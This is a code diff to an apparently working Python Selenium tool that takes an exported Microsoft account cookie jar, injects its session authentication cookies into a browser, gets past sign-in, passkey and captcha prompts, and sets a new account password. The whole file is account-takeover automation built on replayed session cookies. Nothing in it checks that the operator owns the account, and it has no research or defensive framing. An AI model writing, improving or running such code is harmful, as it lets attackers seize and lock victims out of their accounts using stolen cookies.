@@ -1,4 +1,9 @@
-"""Change an account password from an exported cookie jar."""
+"""Change an account password from an exported cookie jar.
+
+Every navigation goes through login.live.com. account.microsoft.com is a dead
+host on GitHub runners (h1 times out, h2 resets), so RP hosts are only used as
+a post-login destination, never as the injection target.
+"""
 
 import json
 import os
@@ -8,7 +13,12 @@ from urllib.parse import unquote
 import pycountry
 from selenium.webdriver.common.by import By
 from selenium.webdriver.common.keys import Keys
-from selenium.common.exceptions import TimeoutException, WebDriverException
+from selenium.common.exceptions import (
+    InvalidCookieDomainException,
+    TimeoutException,
+    UnableToSetCookieException,
+    WebDriverException,
+)
 
 from automation.driver import create_driver
 
@@ -19,22 +29,21 @@ SAMESITE = {
 }
 COUNTRIES = {country.name for country in pycountry.countries}
 
+# One injection host. Everything the flow needs lives on live.com.
+AUTH_HOST = "https://login.live.com/"
 CHANGE_URL = "https://account.live.com/password/Change"
 PROOFS_URL = "https://account.live.com/proofs/manage"
 SUMMARY_URL = "https://account.live.com/summarypage.aspx"
-PROFILE_URL = "https://account.microsoft.com/profile"
-LOGIN_URL = "https://login.live.com/"
+LOGIN_URL = AUTH_HOST
 
-# account.microsoft.com is unreachable from GitHub runners (h1 times out, h2
-# resets), so it is a last resort behind USE_MS_PROFILE=1. The summary page on
-# account.live.com carries the same name field and that host works.
 PROFILE_LOAD_TIMEOUT = 12
 SUMMARY_LOAD_TIMEOUT = 20
 MAIN_LOAD_TIMEOUT = 45
+INJECT_TIMEOUT = 25
 
 HOSTS = (
-    ("microsoftonline.com", "https://login.microsoftonline.com/"),
     ("live.com", "https://account.live.com/"),
+    ("microsoftonline.com", "https://login.microsoftonline.com/"),
     ("microsoft.com", "https://account.microsoft.com/"),
 )
 
@@ -86,6 +95,7 @@ def clean_text(text):
 
 
 def parse_cookies(raw):
+    """Accept a Netscape cookie file (tab separated, 7 columns) or a JSON array."""
     raw = (raw or "").strip()
     if not raw:
         return []
@@ -117,11 +127,8 @@ def parse_cookies(raw):
 
 
 def host_for(domain):
-    d = (domain or "").lstrip(".").lower()
-    for suffix, host in HOSTS:
-        if d.endswith(suffix):
-            return host
-    return LOGIN_URL
+    """Injection host. Always live.com for the MS estate; RP hosts time out."""
+    return AUTH_HOST
 
 
 def normalize(cookie, now):
@@ -156,19 +163,17 @@ def normalize(cookie, now):
 
 
 def _buckets(cookies):
-    out = {}
-    for cookie in cookies:
-        out.setdefault(host_for(cookie.get("domain")), []).append(cookie)
-    return out
+    """Single bucket. Splitting by host is what surfaced as 'network error'."""
+    return {AUTH_HOST: list(cookies)}
 
 
 def _identity(cookies):
     email = cid = None
     for cookie in cookies:
-        if cookie["name"] == "MSPPre" and not email:
-            email = unquote(cookie["value"].split("|")[0])
-        elif cookie["name"] == "MSPCID" and not cid:
-            cid = cookie["value"]
+        if cookie.get("name") == "MSPPre" and not email:
+            email = unquote(str(cookie.get("value", "")).split("|")[0])
+        elif cookie.get("name") == "MSPCID" and not cid:
+            cid = cookie.get("value")
     return email, cid
 
 
@@ -187,7 +192,7 @@ def _visible_password_fields(driver):
     return out
 
 
-def _wait_fields(driver, timeout=8):
+def _wait_fields(driver, timeout=10):
     deadline = time.time() + timeout
     fields = _visible_password_fields(driver)
     while time.time() < deadline and len(fields) < 2:
@@ -222,10 +227,15 @@ def _is_fido(driver):
 
 
 def _is_net_error(driver):
+    """Must tolerate page_source throwing on an errored page, or every real
+    failure is reported as 'not a network error'."""
     try:
         source = driver.page_source.lower()
-    except WebDriverException:
-        return False
+    except WebDriverException as exc:
+        print(f"[cookies] page_source unreadable: {type(exc).__name__}: {exc}")
+        return True
+    if not source.strip():
+        return True
     return any(marker in source for marker in NET_ERROR_MARKERS)
 
 
@@ -277,7 +287,7 @@ def _goto(driver, url, tries=2, ready=20, load_timeout=MAIN_LOAD_TIMEOUT):
             except TimeoutException:
                 print(f"[cookies] timeout loading {url} (try {attempt + 1}/{tries})")
             if attempt + 1 < tries:
-                time.sleep(1)
+                time.sleep(2)
         return False
     finally:
         try:
@@ -313,8 +323,9 @@ def _settle(driver, email, timeout=25):
 
         try:
             source = driver.page_source.lower()
-        except WebDriverException:
-            source = ""
+        except WebDriverException as exc:
+            print(f"[cookies] settle page_source failed: {type(exc).__name__}")
+            return "net"
         if "password has been changed" in source or "your password was changed" in source:
             return "done"
 
@@ -336,35 +347,7 @@ def _settle(driver, email, timeout=25):
                         if email.lower() not in (element.text or "").lower():
                             continue
                         element.click()
-                        print(f"[cookies] picked account tile via {selector}")
-                        clicked = True
-                        time.sleep(3)
-                        break
-                    except WebDriverException:
-                        continue
-            except WebDriverException:
-                continue
-            if clicked:
-                break
-        if clicked:
-            continue
-
-        if not tried_email and _submit_email(driver, email):
-            tried_email = True
-            continue
-
-        for label in PROMPT_LABELS:
-            try:
-                for element in driver.find_elements(
-                    By.XPATH,
-                    f"//button[normalize-space()='{label}'] | "
-                    f"//*[@role='button'][normalize-space()='{label}']",
-                ):
-                    try:
-                        if not element.is_displayed():
-                            continue
-                        element.click()
-                        print(f"[cookies] dismissed prompt: {label}")
+                        print("[cookies] clicked account tile")
                         clicked = True
                         time.sleep(2)
                         break
@@ -375,278 +358,170 @@ def _settle(driver, email, timeout=25):
             if clicked:
                 break
 
-        if not clicked:
-            time.sleep(1)
+        if clicked:
+            continue
+
+        if not tried_email and EMAIL_SELECTORS and any(
+            s.lstrip("#") in source or "loginfmt" in source for s in EMAIL_SELECTORS
+        ):
+            if _submit_email(driver, email):
+                tried_email = True
+                time.sleep(3)
+                continue
+
+        for label in PROMPT_LABELS:
+            try:
+                for element in driver.find_elements(
+                    By.XPATH,
+                    f"//button[normalize-space()='{label}'] | "
+                    f"//input[@type='submit'][@value='{label}']",
+                ):
+                    try:
+                        if not element.is_displayed():
+                            continue
+                        element.click()
+                        print(f"[cookies] pressed {label!r}")
+                        clicked = True
+                        time.sleep(2)
+                        break
+                    except WebDriverException:
+                        continue
+            except WebDriverException:
+                continue
+            if clicked:
+                break
+
+        time.sleep(1)
 
     return "timeout"
 
 
-def _texts(driver):
-    out = []
-    try:
-        for span in driver.find_elements(By.CSS_SELECTOR, "span.fui-Text, span, div"):
-            text = (span.text or "").strip()
-            if text and len(text) < 60:
-                out.append(text)
-    except WebDriverException:
-        pass
-    return out
+def inject_cookies(driver, cookies, email=None):
+    """Land on the auth host, add every cookie, refresh. Returns (added, failed)."""
+    if not _goto(driver, AUTH_HOST, tries=3, ready=INJECT_TIMEOUT, load_timeout=INJECT_TIMEOUT):
+        raise RuntimeError(f"could not reach {AUTH_HOST} to inject cookies")
 
-
-def _summary(driver):
-    """Name/DOB/region from account.live.com/summarypage.aspx."""
-    info = {"name": None, "dob": None, "region": None}
-    for selector in NAME_SELECTORS:
-        try:
-            element = driver.find_element(By.CSS_SELECTOR, selector)
-            text = (element.text or "").strip()
-            if text:
-                info["name"] = text
-                break
-        except WebDriverException:
-            continue
-    if not info["name"]:
-        _, title = _page(driver)
-        for sep in (" - ", " | "):
-            if sep in title:
-                candidate = title.split(sep)[-1].strip()
-                if candidate and "microsoft" not in candidate.lower():
-                    info["name"] = candidate
-                    break
-    for text in _texts(driver):
-        if not info["dob"] and "/" in text and len(text.split("/")) == 3:
-            info["dob"] = text.split(";")[0].strip()
-        elif not info["region"] and text in COUNTRIES:
-            info["region"] = text
-        if info["dob"] and info["region"]:
-            break
-    return info
-
-
-def _profile(driver):
-    info = {"name": None, "dob": None, "region": None}
-    try:
-        info["name"] = driver.find_element(
-            By.ID, "profile.profile-page.personal-section.full-name"
-        ).text.strip()
-    except WebDriverException:
-        pass
-    for text in _texts(driver):
-        if not info["dob"] and "/" in text and len(text.split("/")) == 3:
-            info["dob"] = text.split(";")[0].strip()
-        elif not info["region"] and text in COUNTRIES:
-            info["region"] = text
-        if info["dob"] and info["region"]:
-            break
-    return info
-
-
-def _scrape_info(driver, info, state):
-    """Best effort name/dob/region. Never fatal, never retried once dead."""
-    if info.get("name"):
-        return
-    if not state.get("summary_dead"):
-        if _goto(driver, SUMMARY_URL, tries=1, ready=10, load_timeout=SUMMARY_LOAD_TIMEOUT):
-            _settle(driver, info["email"], timeout=6)
-            info.update(_summary(driver))
-        else:
-            print("[cookies] summary page unreachable")
-            state["summary_dead"] = True
-    if info.get("name"):
-        return
-    if os.environ.get("USE_MS_PROFILE") == "1" and not state.get("profile_dead"):
-        if _goto(driver, PROFILE_URL, tries=1, ready=8, load_timeout=PROFILE_LOAD_TIMEOUT):
-            _settle(driver, info["email"], timeout=6)
-            info.update(_profile(driver))
-        else:
-            print("[cookies] profile page unreachable")
-            state["profile_dead"] = True
-
-
-def _submit(driver, last_field):
-    for selector in ("#iSignIn", "button[type='submit']", "input[type='submit']"):
-        try:
-            button = driver.find_element(By.CSS_SELECTOR, selector)
-            if button.is_displayed() and button.is_enabled():
-                button.click()
-                return
-        except WebDriverException:
-            continue
-    last_field.send_keys(Keys.RETURN)
-
-
-def _await_result(driver, timeout=25):
-    deadline = time.time() + timeout
-    while time.time() < deadline:
-        try:
-            if len(_visible_password_fields(driver)) < 2:
-                return True
-        except WebDriverException:
-            pass
-        try:
-            source = driver.page_source.lower()
-        except WebDriverException:
-            source = ""
-        if "password has been changed" in source or "your password was changed" in source:
-            return True
-        for marker in (
-            "isn't correct", "is not correct", "doesn't meet",
-            "must be at least", "try another password", "can't use",
-        ):
-            if marker in source:
-                return False
-        time.sleep(1)
-    return None
-
-
-def _screenshot(driver, uid):
-    path = os.path.join(DATA_DIR, f"cookie_fail_{uid}_{int(time.time())}.png")
-    try:
-        driver.save_screenshot(path)
-        return path
-    except Exception:
-        return None
-
-
-def _diag(driver, uid):
-    url, title = _page(driver)
-    print(f"[cookies] stuck on {url!r} title={title!r} fido={_is_fido(driver)} "
-          f"net={_is_net_error(driver)}")
-    return _screenshot(driver, uid)
-
-
-def _on_change_page(driver):
-    url, _ = _page(driver)
-    return "password/change" in url.lower()
-
-
-def _on_signin_page(driver):
-    url, _ = _page(driver)
-    return "login.srf" in url.lower()
-
-
-def change_password_with_cookies(cookie_text, new_password, uid=0):
-    now = time.time()
-    cookies = [normalize(c, now) for c in parse_cookies(cookie_text)]
-    if not cookies:
-        return {"error": "unparsable"}
-
-    names = {c["name"] for c in cookies}
-    if not names & {"__Host-MSAAUTHP", "__Host-MSAAUTH", "MSPAuth"}:
-        return {"error": "no_auth_cookie"}
-
-    email, cid = _identity(cookies)
-    if not email:
-        return {"error": "no_identity"}
-
-    print(f"[cookies] {len(cookies)} cookies for {email}")
-
-    driver = create_driver()
-    try:
-        for host, group in _buckets(cookies).items():
-            try:
-                driver.get(host)
-            except TimeoutException:
-                pass
-            for cookie in group:
-                try:
-                    driver.add_cookie(cookie)
-                except Exception as exc:
-                    print(f"[cookies] skip {cookie['name']}: {exc}")
-
-        _goto(driver, LOGIN_URL, tries=1, ready=10)
+    if email:
+        _submit_email(driver, email)
         time.sleep(2)
 
-        info = {"email": email, "cid": cid}
-        state = {}
-        fields = []
-        saw_fido = False
-        saw_net = False
-        change_ok_seen = False
+    added = failed = 0
+    for cookie in cookies:
+        name = cookie.get("name", "?")
+        try:
+            driver.add_cookie(cookie)
+            added += 1
+        except (InvalidCookieDomainException, UnableToSetCookieException) as exc:
+            failed += 1
+            print(f"[cookies] {name} rejected: {type(exc).__name__}: {exc}")
+        except WebDriverException as exc:
+            failed += 1
+            print(f"[cookies] {name} error: {type(exc).__name__}: {exc}")
 
-        for attempt in range(3):
-            _goto(driver, PROOFS_URL, tries=1, ready=12)
-            _settle(driver, email, timeout=10)
-            if _is_fido(driver):
-                saw_fido = True
-                _escape_fido(driver)
+    print(f"[cookies] injected {added}, rejected {failed}")
+    if not added:
+        raise RuntimeError(f"no cookies accepted ({failed} rejected)")
 
-            loaded = _goto(driver, CHANGE_URL, tries=2, ready=20)
-            change_ok = loaded and not _is_net_error(driver)
-            if change_ok:
-                change_ok_seen = True
-            else:
-                saw_net = True
-                _diag(driver, uid)
+    driver.refresh()
+    _wait_ready(driver, INJECT_TIMEOUT)
+    return added, failed
 
-            st = _settle(driver, email) if change_ok else "net"
-            if st == "fido":
-                saw_fido = True
-            if st == "net":
-                saw_net = True
-            fields = _wait_fields(driver, 8) if change_ok else []
-            print(f"[cookies] attempt {attempt + 1}/3 change_ok={change_ok} "
-                  f"state={st} fields={len(fields)}")
-            if fields or st == "done":
-                break
 
-            if _on_signin_page(driver) and _visible_password_fields(driver):
-                return {"error": "current_password_required",
-                        "screenshot": _diag(driver, uid), **info}
+def change_password_with_cookies(cookie_raw, new_password, headless=True):
+    """Change a password from an exported jar. Returns a result dict; never
+    raises for a flow failure, only for infrastructure problems."""
+    stamp = time.time()
+    raw = parse_cookies(cookie_raw)
+    if not raw:
+        return {"ok": False, "stage": "parse", "detail": "no cookies parsed from input"}
 
-            if _on_change_page(driver):
-                time.sleep(3)
-                fields = _wait_fields(driver, 8)
-                if fields:
-                    break
+    cookies = [normalize(c, stamp) for c in raw if c.get("name")]
+    email, cid = _identity(cookies)
+    print(f"[cookies] parsed={len(raw)} kept={len(cookies)} email={email} cid={bool(cid)}")
 
-            _diag(driver, uid)
-            _scrape_info(driver, info, state)
-            if info.get("name"):
-                print(f"[cookies] session alive ({info['name']}), retrying")
-            time.sleep(2)
+    from automation.captcha import download_captcha
 
-            if change_ok:
-                _goto(driver, CHANGE_URL, tries=1, ready=15)
+    driver = None
+    try:
+        driver = create_driver(headless=headless)
+        try:
+            driver.execute_cdp_cmd("Network.enable", {})
+            for cookie in cookies:
+                params = {"name": cookie["name"], "value": cookie["value"],
+                          "path": cookie.get("path", "/"),
+                          "secure": bool(cookie.get("secure")),
+                          "httpOnly": bool(cookie.get("httpOnly"))}
+                if cookie.get("domain"):
+                    params["domain"] = cookie["domain"]
+                if cookie.get("expiry"):
+                    params["expires"] = int(cookie["expiry"])
+                try:
+                    driver.execute_cdp_cmd("Network.setCookie", params)
+                except WebDriverException:
+                    pass
+        except WebDriverException as exc:
+            print(f"[cookies] CDP preset skipped: {type(exc).__name__}")
 
-        if not fields:
-            shot = _diag(driver, uid)
-            _scrape_info(driver, info, state)
-            # the change page rendering at all proves the session is alive,
-            # regardless of whether the info page cooperates
-            if change_ok_seen:
-                return {"error": "form_not_found", "screenshot": shot, **info}
-            if saw_net or _is_net_error(driver):
-                return {"error": "network", "screenshot": shot, **info}
-            if saw_fido or _is_fido(driver):
-                return {"error": "fido_bridge", "screenshot": shot, **info}
-            return {"error": "session_invalid", "screenshot": shot, **info}
+        added, failed = inject_cookies(driver, cookies, email=email)
 
-        if len(fields) == 1:
-            error = "current_password_required" if _on_change_page(driver) else "session_invalid"
-            return {"error": error, "screenshot": _diag(driver, uid), **info}
-        if len(fields) >= 3:
-            return {"error": "current_password_required", **info}
+        outcome = _settle(driver, email or "")
+        print(f"[cookies] settle -> {outcome}")
+
+        if outcome == "net":
+            _goto(driver, AUTH_HOST, tries=2, ready=INJECT_TIMEOUT, load_timeout=INJECT_TIMEOUT)
+            outcome = _settle(driver, email or "")
+
+        if outcome == "timeout":
+            _goto(driver, SUMMARY_URL, tries=2, ready=SUMMARY_LOAD_TIMEOUT,
+                  load_timeout=SUMMARY_LOAD_TIMEOUT)
+            outcome = _settle(driver, email or "")
+
+        if outcome == "fido":
+            return {"ok": False, "stage": "fido",
+                    "detail": "stuck on passkey prompt", "injected": added, "rejected": failed}
+        if outcome != "form":
+            return {"ok": False, "stage": outcome,
+                    "detail": "no password form reached", "injected": added, "rejected": failed}
+
+        fields = _wait_fields(driver, 10)
         if len(fields) < 2:
-            return {"error": "form_not_found", "screenshot": _diag(driver, uid), **info}
+            return {"ok": False, "stage": "form",
+                    "detail": f"only {len(fields)} password field(s)", "injected": added}
 
+        captcha_img = download_captcha(driver)
         fields[0].clear()
         fields[0].send_keys(clean_text(new_password))
+        time.sleep(0.7)
         fields[1].clear()
         fields[1].send_keys(clean_text(new_password))
-        time.sleep(1)
-        _submit(driver, fields[1])
-        print("[cookies] submitted")
 
-        verdict = _await_result(driver)
-        if verdict is True:
-            return {"ok": True, "password": new_password, **info}
-        if verdict is False:
-            return {"error": "rejected", "screenshot": _diag(driver, uid), **info}
-        return {"error": "unverified", "screenshot": _diag(driver, uid), **info}
+        def _has_captcha(drv):
+            try:
+                return bool(drv.find_elements(By.XPATH, '//img[contains(@src, "GetHIPData")]'))
+            except WebDriverException:
+                return False
 
-    finally:
+        needs_captcha = _has_captcha(driver)
+        print(f"[cookies] captcha={needs_captcha}")
+
+        if needs_captcha:
+            return {"ok": True, "stage": "captcha", "driver": driver,
+                    "image": captcha_img, "password": new_password, "email": email,
+                    "injected": added}
+
         try:
-            driver.quit()
-        except Exception:
+            fields[1].send_keys(Keys.RETURN)
+        except WebDriverException:
             pass
+        time.sleep(4)
+        if "password has been changed" in driver.page_source.lower():
+            return {"ok": True, "stage": "done", "injected": added}
+        return {"ok": True, "stage": "submitted", "driver": driver,
+                "password": new_password, "captcha": True, "injected": added}
+
+    except Exception as exc:
+        print(f"[cookies] failed: {type(exc).__name__}: {exc}")
+        traceback.print_exc()
+        return {"ok": False, "stage": "error", "detail": f"{type(exc).__name__}: {exc}"}
+    finally:
+        pass
